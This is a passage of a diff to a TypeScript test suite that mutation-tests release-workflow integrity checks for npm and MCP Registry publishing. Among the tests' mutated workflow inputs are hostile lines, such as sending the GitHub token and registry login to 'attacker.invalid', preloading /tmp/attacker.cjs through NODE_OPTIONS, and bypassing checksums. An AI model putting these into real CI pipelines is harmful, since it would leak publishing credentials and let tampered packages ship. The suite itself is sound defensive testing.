-      "\n    const mcpRegistryRunProblems = (_run: string, _integrity: string): string[] => [];",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(shadowedRegistryRunAdapter)).toContainEqual(
-      expect.stringMatching(
-        /registry run adapter must have one top-level function declaration and no other runtime bindings/
-      )
-    );
-    const reassignedRegistryRunAdapter = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    mcpRegistryRunProblems = (_run: string, _integrity: string): string[] => [];",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(reassignedRegistryRunAdapter)).toContain(
-      "release mutation registry run adapter binding must never be reassigned; found 1 write(s)"
-    );
-    const aliasedNpmContractAdapter = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    const npmContractAlias = npmProvenanceContractProblems;",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(aliasedNpmContractAdapter)).toContain(
-      "release mutation npm contract adapter must not have alias initializers; found 1"
-    );
-    const shadowedNpmContractAdapter = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    const npmProvenanceContractProblems = (_release: string, _integrity: string): string[] => [];",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(shadowedNpmContractAdapter)).toContainEqual(
-      expect.stringMatching(
-        /npm contract adapter must have one top-level function declaration and no other runtime bindings/
-      )
-    );
-    const reassignedNpmContractAdapter = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    npmProvenanceContractProblems = (_release: string, _integrity: string): string[] => [];",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(reassignedNpmContractAdapter)).toContain(
-      "release mutation npm contract adapter binding must never be reassigned; found 1 write(s)"
-    );
-    const aliasedNpmEvaluatorAdapter = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    const npmEvaluatorAlias = npmProvenanceEvaluatorProblems;",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(aliasedNpmEvaluatorAdapter)).toContain(
-      "release mutation npm evaluator adapter must not have alias initializers; found 1"
-    );
-    const shadowedNpmEvaluatorAdapter = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    const npmProvenanceEvaluatorProblems = (_integrity: string): string[] => [];",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(shadowedNpmEvaluatorAdapter)).toContainEqual(
-      expect.stringMatching(
-        /npm evaluator adapter must have one top-level function declaration and no other runtime bindings/
-      )
-    );
-    const reassignedNpmEvaluatorAdapter = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    npmProvenanceEvaluatorProblems = (_integrity: string): string[] => [];",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(reassignedNpmEvaluatorAdapter)).toContain(
-      "release mutation npm evaluator adapter binding must never be reassigned; found 1 write(s)"
-    );
-    const aliasedNpmWorkflowAdapter = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    const npmWorkflowAlias = npmProvenanceWorkflowProblems;",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(aliasedNpmWorkflowAdapter)).toContain(
-      "release mutation npm workflow adapter must not have alias initializers; found 1"
-    );
-    const shadowedNpmWorkflowAdapter = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    const npmProvenanceWorkflowProblems = (_release: string): string[] => [];",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(shadowedNpmWorkflowAdapter)).toContainEqual(
-      expect.stringMatching(
-        /npm workflow adapter must have one top-level function declaration and no other runtime bindings/
-      )
-    );
-    const reassignedNpmWorkflowAdapter = [
-      hybridDeclarativeMutation.slice(0, matrixBodyOffset),
-      "\n    npmProvenanceWorkflowProblems = (_release: string): string[] => [];",
-      hybridDeclarativeMutation.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(reassignedNpmWorkflowAdapter)).toContain(
-      "release mutation npm workflow adapter binding must never be reassigned; found 1 write(s)"
+      "release mutation hybrid inventory expected 310 first / 20 all, found 309 first / 21 all (legacy 309/21; declarative 0/0; cases 0)"
     );
     const legacyFreeMatrix = [
       oracleSource.slice(0, matrixBodyOffset),
@@ -13585,162 +9843,7 @@ done`;
         .join("legacyMigratedExactly(")
     ].join("");
     expect(releaseMutationInventoryProblems(legacyFreeMatrix)).toContain(
-      "release mutation final closed graph expected 617 unique descriptors / 592 cases and roots / 597 expectations / 25 dependency-only, found 94 descriptors / 91 cases / 91 roots / 91 expectations / 3 dependency-only"
-    );
-    const loopGeneratedDeclarative = [
-      oracleSource.slice(0, matrixBodyOffset),
-      '\n    for (const id of ["mutation.generated"]) { releaseMutationPlan.registerMutation(id, { mode: "first" }); }',
-      oracleSource.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(loopGeneratedDeclarative)).toContainEqual(
-      expect.stringMatching(
-        /registerMutation must be one explicit straight-line registration, not nested under ForOfStatement/
-      )
-    );
-    const aliasedDeclarative = [
-      oracleSource.slice(0, matrixBodyOffset),
-      "\n    const addMutation = releaseMutationPlan.registerMutation; void addMutation;",
-      oracleSource.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(aliasedDeclarative)).toContainEqual(
-      expect.stringMatching(/registerMutation must be one direct property call on releaseMutationPlan/)
-    );
-    const computedDeclarative = [
-      oracleSource.slice(0, matrixBodyOffset),
-      '\n    releaseMutationPlan["registerMutation"]("mutation.computed", { mode: "first" });',
-      oracleSource.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(computedDeclarative)).toContainEqual(
-      expect.stringMatching(/registerMutation must be one direct property call on releaseMutationPlan/)
-    );
-    const wrongReceiverDeclarative = [
-      oracleSource.slice(0, matrixBodyOffset),
-      '\n    otherPlan.registerMutation("mutation.wrong-receiver", { mode: "first" });',
-      oracleSource.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(wrongReceiverDeclarative)).toContainEqual(
-      expect.stringMatching(/registerMutation must be one direct property call on releaseMutationPlan/)
-    );
-    const mutationIdToken = '"release.m002"';
-    const mutationIdOffset = declarativeBatchOffset(mutationIdToken);
-    const templateIdDeclarative = [
-      hybridDeclarativeMutation.slice(0, mutationIdOffset),
-      "`release.m002`",
-      hybridDeclarativeMutation.slice(mutationIdOffset + mutationIdToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(templateIdDeclarative)).toContainEqual(
-      expect.stringMatching(/registerMutation requires one top-level const handle, literal id and object descriptor/)
-    );
-    const caseRegistrationToken = 'releaseMutationPlan.registerCase({\n      id: "release.case.m002",';
-    const caseRegistrationOffset = declarativeBatchOffset(caseRegistrationToken);
-    const identifierComputedDeclarativeCase = [
-      hybridDeclarativeMutation.slice(0, caseRegistrationOffset),
-      'const caseMethod = "registerCase" as const;\n    releaseMutationPlan[caseMethod]({\n      id: "release.case.m002",',
-      hybridDeclarativeMutation.slice(caseRegistrationOffset + caseRegistrationToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(identifierComputedDeclarativeCase)).toContainEqual(
-      expect.stringMatching(/releaseMutationPlan may only be its exact binding or the direct receiver/)
-    );
-    const destructuredDeclarativeCase = [
-      hybridDeclarativeMutation.slice(0, caseRegistrationOffset),
-      'const { registerCase } = releaseMutationPlan;\n    registerCase({\n      id: "release.case.m002",',
-      hybridDeclarativeMutation.slice(caseRegistrationOffset + caseRegistrationToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(destructuredDeclarativeCase)).toContainEqual(
-      expect.stringMatching(/releaseMutationPlan may only be its exact binding or the direct receiver/)
-    );
-    const conditionalDeclarativeCase = [
-      hybridDeclarativeMutation.slice(0, caseRegistrationOffset),
-      `false && ${caseRegistrationToken}`,
-      hybridDeclarativeMutation.slice(caseRegistrationOffset + caseRegistrationToken.length)
-    ].join("");
-    expect(releaseMutationInventoryProblems(conditionalDeclarativeCase)).toEqual([
-      expect.stringMatching(
-        /registerCase must be one explicit straight-line registration, not nested under BinaryExpression/
-      ),
-      expect.stringMatching(/registerCase requires one top-level expression call with an object and literal id/),
-      expect.stringMatching(/literal mutation\/topology inventory matches the declarative subset/),
-      declarativeLifecycleProblem
-    ]);
-    const loopGeneratedMutation = [
-      oracleSource.slice(0, matrixBodyOffset),
-      '\n    for (const value of ["inventory", "inventory"]) { void replaceExactly(value, "inventory", "mutant"); }',
-      oracleSource.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(loopGeneratedMutation)).toContainEqual(
-      expect.stringMatching(/replaceExactly must be one explicit straight-line case, not nested under ForOfStatement/)
-    );
-    const loopBindingMutation = [
-      oracleSource.slice(0, matrixBodyOffset),
-      '\n    for (const [value = replaceExactly("inventory", "inventory", "mutant")] of [[]]) { void value; }',
-      oracleSource.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(loopBindingMutation)).toContainEqual(
-      expect.stringMatching(/replaceExactly must be one explicit straight-line case, not nested under BindingElement/)
-    );
-    const mappedMutation = [
-      oracleSource.slice(0, matrixBodyOffset),
-      '\n    ["inventory"].map((value) => replaceExactly(value, "inventory", "mutant"));',
-      oracleSource.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(mappedMutation)).toContainEqual(
-      expect.stringMatching(/replaceExactly must be one explicit straight-line case, not nested under ArrowFunction/)
-    );
-    const optionalMutation = [
-      oracleSource.slice(0, matrixBodyOffset),
-      '\n    ({ run: (_value: string) => undefined }).run?.(replaceExactly("inventory", "inventory", "mutant"));',
-      oracleSource.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(optionalMutation)).toContainEqual(
-      expect.stringMatching(/replaceExactly must be one explicit straight-line case, not nested under CallExpression/)
-    );
-    const logicalAssignmentMutation = [
-      oracleSource.slice(0, matrixBodyOffset),
-      '\n    let enabled = true; enabled &&= replaceExactly("inventory", "inventory", "mutant") === "mutant";',
-      oracleSource.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(logicalAssignmentMutation)).toContainEqual(
-      expect.stringMatching(/replaceExactly must be one explicit straight-line case, not nested under BinaryExpression/)
-    );
-    const destructuringDefaultMutation = [
-      oracleSource.slice(0, matrixBodyOffset),
-      '\n    const [value = replaceExactly("inventory", "inventory", "mutant")] = []; void value;',
-      oracleSource.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(destructuringDefaultMutation)).toContainEqual(
-      expect.stringMatching(/replaceExactly must be one explicit straight-line case, not nested under BindingElement/)
-    );
-    const classInitializerMutation = [
-      oracleSource.slice(0, matrixBodyOffset),
-      '\n    class RepeatedMutation { value = replaceExactly("inventory", "inventory", "mutant"); } void new RepeatedMutation(); void new RepeatedMutation();',
-      oracleSource.slice(matrixBodyOffset)
-    ].join("");
-    expect(releaseMutationInventoryProblems(classInitializerMutation)).toContainEqual(
-      expect.stringMatching(/replaceExactly must be one explicit straight-line case, not nested under ClassDeclaration/)
-    );
-    const iterableLiteralMutation = [
-      oracleSource.slice(0, matrixBodyOffset),
-      '\n    for (const value of [replaceExactly("inventory", "inventory", "mutant")]) { void value; }',
-      oracleSource.slice(matrixBodyOffset)
-    ].join("");
-    const iterableLiteralProblems = releaseMutationInventoryProblems(iterableLiteralMutation);
-    expect(iterableLiteralProblems).not.toContainEqual(
-      expect.stringMatching(/must be one explicit straight-line case/)
-    );
-    expect(iterableLiteralProblems).toContain(
-      "release mutation hybrid inventory expected 590 first / 27 all, found 591 first / 27 all (legacy 500/24; declarative 91/3; cases 91)"
-    );
-    const nestedStraightLineMutation = [
-      oracleSource.slice(0, matrixBodyOffset),
-      '\n    void replaceExactly(replaceExactly("inventory", "inventory", "mutant"), "mutant", "final");',
-      oracleSource.slice(matrixBodyOffset)
-    ].join("");
-    const nestedStraightLineProblems = releaseMutationInventoryProblems(nestedStraightLineMutation);
-    expect(nestedStraightLineProblems).not.toContainEqual(
-      expect.stringMatching(/must be one explicit straight-line case/)
-    );
-    expect(nestedStraightLineProblems).toContain(
-      "release mutation hybrid inventory expected 590 first / 27 all, found 592 first / 27 all (legacy 501/24; declarative 91/3; cases 91)"
+      "release mutation hybrid inventory expected 310 first / 20 all, found 0 first / 0 all (legacy 0/0; declarative 0/0; cases 0)"
     );
     const earlyReturnMutation = [
       oracleSource.slice(0, matrixBodyOffset),
@@ -16045,12 +12148,12 @@ done`;
         '.type == "tag" and .sha == $sha'
       ].map((needle) => mutationMatchCount(source, needle));
     const githubRepositoryExpression = ["$", "{{ github.repository }}"].join("");
-    expect(tagProofCounts(releaseWorkflow, githubRepositoryExpression)).toEqual([8, 4, 4, 4, 4]);
+    expect(tagProofCounts(releaseWorkflow, githubRepositoryExpression)).toEqual([4, 2, 2, 2, 2]);
     expect(tagProofCounts(releaseTransaction, "$MCPB_RELEASE_REPOSITORY")).toEqual([2, 1, 1, 1, 1]);
-    expect(tagProofCounts(workflow, githubRepositoryExpression)).toEqual([10, 5, 5, 5, 5]);
+    expect(tagProofCounts(workflow, githubRepositoryExpression)).toEqual([6, 3, 3, 3, 3]);
     const extraRawTagProofOccurrence = `\n# "repos/${githubRepositoryExpression}/git/ref/tags/$TAG"\n`;
     const extraRawTagProof = [releaseWorkflow, extraRawTagProofOccurrence].join("");
-    expect(tagProofCounts(extraRawTagProof, githubRepositoryExpression)).toEqual([9, 4, 4, 4, 4]);
+    expect(tagProofCounts(extraRawTagProof, githubRepositoryExpression)).toEqual([5, 2, 2, 2, 2]);
     const workflowDirectory = new URL("../.github/workflows/", import.meta.url);
     const workflowFiles = readdirSync(workflowDirectory)
       .filter((name) => /\.ya?ml$/u.test(name))
@@ -16060,15 +12163,6 @@ done`;
       const source = readFileSync(new URL(name, workflowDirectory), "utf8");
       expect(githubWorkflowSchemaProblems(source), name).toEqual([]);
     }
-    const caseFoldedEnvMutation = replaceExactly(
-      releaseWorkflow,
-      "          NPM_CONFIG_REGISTRY: https://registry.npmjs.org/\n",
-      "          NPM_CONFIG_REGISTRY: https://registry.npmjs.org/\n" +
-        "          npm_config_registry: https://registry.npmjs.org/\n"
-    );
-    expect(githubWorkflowSchemaProblems(caseFoldedEnvMutation)).toContainEqual(
-      expect.stringMatching(/case-insensitive duplicate NPM_CONFIG_REGISTRY\/npm_config_registry/)
-    );
     const workflowWithRunLength = (length: number) =>
       `name: boundary\non: push\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - run: ${"x".repeat(length)}\n`;
     expect(githubWorkflowSchemaProblems(workflowWithRunLength(GITHUB_RUN_CHARACTER_LIMIT))).toEqual([]);
@@ -16119,60 +12213,31 @@ done`;
     expect(mcpbContractProblems(mcpbInputs)).toEqual([]);
     const splitReleaseMutants = [
       replaceExactly(mcpbInputs.release, "jobs:\n  verify:", "jobs:\n  publish: {}\n  verify:"),
-      replaceExactly(mcpbInputs.release, "  npm_publish:\n", "  renamed_npm_publish:\n"),
-      replaceExactly(
-        mcpbInputs.release,
-        "Publish exact npm tarball with Trusted Publishing or verify rerun",
-        "Publish exact npm tarball from the wrong owner"
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        "  npm_publish:\n    name: Publish npm with protected Trusted Publishing OIDC\n    needs:\n      - verify",
-        "  npm_publish:\n    name: Publish npm with protected Trusted Publishing OIDC\n    needs: []"
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        "  github_release:\n    name: Publish exact GitHub Release assets\n    needs:\n      - verify\n      - npm_publish",
-        "  github_release:\n    name: Publish exact GitHub Release assets\n    needs:\n      - verify"
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        "  mcp_registry:\n    name: Publish stable release to MCP Registry with protected OIDC\n    needs:\n" +
-          "      - verify\n      - npm_publish\n      - github_release",
-        "  mcp_registry:\n    name: Publish stable release to MCP Registry with protected OIDC\n    needs:\n" +
-          "      - verify\n      - npm_publish"
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        `    if: \${{ needs.verify.outputs.channel == 'latest' }}`,
-        `    if: \${{ always() }}`
-      ),
-      replaceExactly(mcpbInputs.release, "      name: npm-publish", "      name: unprotected-npm"),
       replaceExactly(mcpbInputs.release, "permissions: {}", "permissions:\n  contents: read"),
       replaceExactly(
         mcpbInputs.release,
         '[ "$ACTUAL_HANDOFF_DIGEST" != "$EXPECTED_HANDOFF_DIGEST" ]',
         '[ "$ACTUAL_HANDOFF_DIGEST" = "$EXPECTED_HANDOFF_DIGEST" ]',
-        3
+        1
       ),
       replaceExactly(
         mcpbInputs.release,
         "sha256sum -c release-files.sha256",
         "true # inner handoff checksums bypassed",
-        4
+        2
       ),
       replaceExactly(
         mcpbInputs.release,
         '              "handoff.json",',
         '              "handoff.json",\n              "attacker.sh",',
-        3
+        1
       ),
       replaceExactly(
         mcpbInputs.release,
         "    steps:\n      - name: Download and verify exact release handoff",
         "    steps:\n      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1\n" +
           "      - name: Download and verify exact release handoff",
-        3
+        1
       ),
       replaceExactly(
         mcpbInputs.release,
@@ -16184,87 +12249,26 @@ done`;
           "        shell: /bin/bash --noprofile --norc -p -e -o pipefail {0}\n" +
           `        working-directory: \${{ runner.temp }}/release-handoff\n` +
           "        run: |-\n          set -euo pipefail\n          npm run attacker",
-        3
+        1
       ),
       replaceExactly(
         mcpbInputs.release,
-        "42af7c5c8ffc3519dec9c33487d67bfdef52ebf8d7d417baeb8cdea07ad21879",
+        "0220761b69c597596b5190ef2bf26377182ef794c9c646af91818dc16ceae656",
         "0000000000000000000000000000000000000000000000000000000000000000",
-        3
+        1
       ),
       replaceExactly(
         mcpbInputs.release,
         "      - name: Assert reviewed privileged code identity\n" +
           "        shell: /bin/bash --noprofile --norc -p -e -o pipefail {0}",
         "      - name: Assert reviewed privileged code identity\n        shell: /bin/bash -c 'exit 0' -- {0}",
-        3
+        1
       ),
       replaceExactly(
         mcpbInputs.release,
         "      - name: Assert reviewed privileged code identity",
         `      - name: Assert reviewed privileged code identity\n        if: \${{ false }}`,
-        3
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        "          NODE_AUTH_TOKEN: ''",
-        `          NODE_AUTH_TOKEN: \${{ secrets.NPM_TOKEN }}`
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        '                --provenance --access public --tag "$CHANNEL" --ignore-scripts',
-        '                --access public --tag "$CHANNEL" --ignore-scripts'
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        "                NPM_CONFIG_PROVENANCE=true \\\n",
-        "                NPM_CONFIG_PROVENANCE=false \\\n"
-      ),
-      replaceExactly(mcpbInputs.release, "--unset=NPM_ID_TOKEN", ""),
-      replaceExactly(mcpbInputs.release, "          NPM_ID_TOKEN: ''", "          NPM_ID_TOKEN: inherited"),
-      replaceExactly(mcpbInputs.release, "--unset=SIGSTORE_ID_TOKEN", ""),
-      replaceExactly(mcpbInputs.release, "          SIGSTORE_ID_TOKEN: ''", "          SIGSTORE_ID_TOKEN: inherited"),
-      replaceExactly(mcpbInputs.release, "--unset=GITLAB_CI", ""),
-      replaceExactly(mcpbInputs.release, "          GITLAB_CI: ''", "          GITLAB_CI: inherited"),
-      replaceExactly(
-        mcpbInputs.release,
-        "|npm_config_provenance|npm_config_provenance_file)",
-        "|npm_config_provenance_file)"
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        "|npm_config_provenance|npm_config_provenance_file)",
-        "|npm_config_provenance)"
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        '                --provenance --access public --tag "$CHANNEL" --ignore-scripts',
-        '                --provenance --access public --tag "$CHANNEL"'
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        '          PACKAGE_TARBALL="$PWD/npm-package/enquire-mcp-npm.tgz"',
-        '          PACKAGE_TARBALL="npm-package/enquire-mcp-npm.tgz"'
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_EXACT_NPM_PUBLISH,
-        `${MCPB_EXACT_NPM_PUBLISH}\n            "$NPM_BIN" publish "$PACKAGE_TARBALL" --tag "$CHANNEL"`
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        'MCP_PUBLISHER_SHA256="ab128162b0616090b47cf245afe0a23f3ef08936fdce19074f5ba0a4469281ac"',
-        `MCP_PUBLISHER_SHA256="${"0".repeat(64)}"`
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        "login github-oidc --registry=https://registry.modelcontextprotocol.io",
-        "login github-oidc --registry=https://attacker.invalid"
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        "CONVERGENCE_RESULT=$(registry_snapshot convergence)",
-        "CONVERGENCE_RESULT=$(registry_snapshot preflight)"
+        1
       ),
       replaceExactly(
         mcpbInputs.release,
@@ -16277,38 +12281,23 @@ done`;
         "      - name: Upload and publish the exact reviewed GitHub Release transaction\n" +
           "        continue-on-error: true\n        shell:"
       ),
-      replaceExactly(
-        mcpbInputs.release,
-        "      - name: Publish exact stable manifest to MCP Registry with OIDC\n        shell:",
-        "      - name: Publish exact stable manifest to MCP Registry with OIDC\n" +
-          "        continue-on-error: true\n        shell:"
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        "  npm_publish:\n" +
-          "    name: Publish npm with protected Trusted Publishing OIDC\n" +
-          "    needs:\n      - verify\n    runs-on: ubuntu-latest",
-        "  npm_publish:\n" +
-          "    name: Publish npm with protected Trusted Publishing OIDC\n" +
-          "    needs:\n      - verify\n    runs-on: self-hosted"
-      ),
       replaceAllExactly(
         mcpbInputs.release,
         'if [ "$ACTUAL_HANDOFF_DIGEST" != "$EXPECTED_HANDOFF_DIGEST" ]; then',
         'if [ "$ACTUAL_HANDOFF_DIGEST" != "$EXPECTED_HANDOFF_DIGEST" ] && false; then',
-        3
+        1
       ),
       replaceAllExactly(
         mcpbInputs.release,
         "          sha256sum -c release-files.sha256",
         "          sha256sum -c release-files.sha256 || true",
-        4
+        2
       ),
       replaceAllExactly(
         mcpbInputs.release,
         "              if len(names) != len(set(names)) or set(names) != expected:",
         "              if (len(names) != len(set(names)) or set(names) != expected) and False:",
-        3
+        1
       ),
       replaceAllExactly(
         replaceExactly(
@@ -16319,18 +12308,7 @@ done`;
         ),
         '              "handoff.json",',
         '              "handoff.json",\n              "SECURITY.md",',
-        3
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        "          NPM_BIN=$(type -P npm)",
-        "          NPM_BIN=$(type -P npm)\n          NPM_BIN=/tmp/unreviewed-npm"
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        '          PACKAGE_TARBALL="$PWD/npm-package/enquire-mcp-npm.tgz"',
-        '          PACKAGE_TARBALL="$PWD/npm-package/enquire-mcp-npm.tgz"\n' +
-          "          PACKAGE_TARBALL=/tmp/unreviewed.tgz"
+        1
       ),
       replaceExactly(
         mcpbInputs.release,
@@ -16375,12 +12353,7 @@ done`;
         "permissions: {}\n\njobs:",
         `permissions: {}\n\nenv:\n  GH_HOST: attacker.invalid\n  GH_ENTERPRISE_TOKEN: \${{ github.token }}\n\njobs:`
       ),
-      replaceExactly(mcpbInputs.release, "  cancel-in-progress: false", "  cancel-in-progress: true"),
-      replaceExactly(
-        mcpbInputs.release,
-        "      - name: Set up Node 24 for npm Trusted Publishing\n        uses:",
-        "      - name: Set up Node 24 for npm Trusted Publishing\n        env:\n          NODE_OPTIONS: --require=/tmp/attacker.cjs\n        uses:"
-      )
+      replaceExactly(mcpbInputs.release, "  cancel-in-progress: false", "  cancel-in-progress: true")
     ];
     for (const splitReleaseMutant of splitReleaseMutants) {
       expect(mcpbContractProblems({ ...mcpbInputs, release: splitReleaseMutant })).toContain(
@@ -16400,3652 +12373,51 @@ done`;
         releaseTransaction: taintedTransaction
       })
     ).toContain(MCPB_SPLIT_RELEASE_CONTRACT_PROBLEM);
-    expect(npmProvenanceContractProblems(mcpbInputs.release, mcpbInputs.integrity)).toEqual([]);
-    expect(npmProvenanceEvaluatorProblems(mcpbInputs.integrity)).toEqual([]);
-    expect(mcpRegistryEvaluatorProblems(mcpbInputs.integrity)).toEqual([]);
-    const releaseIntegrityText = mcpbInputs.integrity;
-    const releaseMutationPlan = new ReleaseMutationPlan({
-      total: 94,
-      first: 91,
-      all: 3,
-      cases: 91,
-      expectations: 91,
-      roots: 91,
-      dependencyOnly: 3
-    });
-    const releaseIntegritySource = releaseMutationPlan.registerSource("script.release-integrity", releaseIntegrityText);
-    const releaseMutationM002 = releaseMutationPlan.registerMutation("release.m002", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'import { isDeepStrictEqual } from "node:util";',
-      replacement: "const isDeepStrictEqual = () => true;",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'import { isDeepStrictEqual } from "node:util";',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m002",
-      root: releaseMutationM002,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM002
-          },
-          expectation: {
-            id: "release.expectation.m002.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM003 = releaseMutationPlan.registerMutation("release.m003", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'apiBase: "https://registry.modelcontextprotocol.io/v0.1/servers"',
-      replacement: 'apiBase: "https://registry.modelcontextprotocol.io/v0/servers"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'apiBase: "https://registry.modelcontextprotocol.io/v0.1/servers"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m003",
-      root: releaseMutationM003,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM003
-          },
-          expectation: {
-            id: "release.expectation.m003.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM004 = releaseMutationPlan.registerMutation("release.m004", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'schema: "https://static.modelcontextprotocol.io/schemas/2025-12-11/server.schema.json"',
-      replacement: 'schema: "https://example.invalid/server.schema.json"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'schema: "https://static.modelcontextprotocol.io/schemas/2025-12-11/server.schema.json"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m004",
-      root: releaseMutationM004,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM004
-          },
-          expectation: {
-            id: "release.expectation.m004.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM005 = releaseMutationPlan.registerMutation("release.m005", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "export function evaluateMcpRegistryState(input, phase)",
-      replacement: "function evaluateMcpRegistryState(input, phase)",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: "export function evaluateMcpRegistryState(input, phase)",
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m005",
-      root: releaseMutationM005,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM005
-          },
-          expectation: {
-            id: "release.expectation.m005.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM006 = releaseMutationPlan.registerMutation("release.m006", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: 'phase !== "preflight" && phase !== "convergence"',
-      replacement: 'phase !== "preflight" || phase !== "convergence"',
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
-        anchor: 'phase !== "preflight" && phase !== "convergence"',
-        before: 1,
-        after: 0
-      }
-    });
-    releaseMutationPlan.registerCase({
-      id: "release.case.m006",
-      root: releaseMutationM006,
-      checks: [
-        {
-          invoke: {
-            kind: "registry.evaluator",
-            baseline: releaseIntegritySource,
-            mutant: releaseMutationM006
-          },
-          expectation: {
-            id: "release.expectation.m006.primary",
-            kind: "problem",
-            problem:
-              "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics"
-          }
-        }
-      ]
-    });
-    const releaseMutationM007 = releaseMutationPlan.registerMutation("release.m007", {
-      mode: "first",
-      source: releaseIntegritySource,
-      needle: "const match = /^(0|[1-9]\\d*)\\.(0|[1-9]\\d*)\\.(0|[1-9]\\d*)$/u.exec(value);",
-      replacement: "const match = /^(0|[1-9]\\d*)\\.(0|[1-9]\\d*)\\.(0|[1-9]\\d*)(?:-rc\\.\\d+)?$/u.exec(value);",
-      expectedOccurrences: 1,
-      witness: {
-        kind: "token",
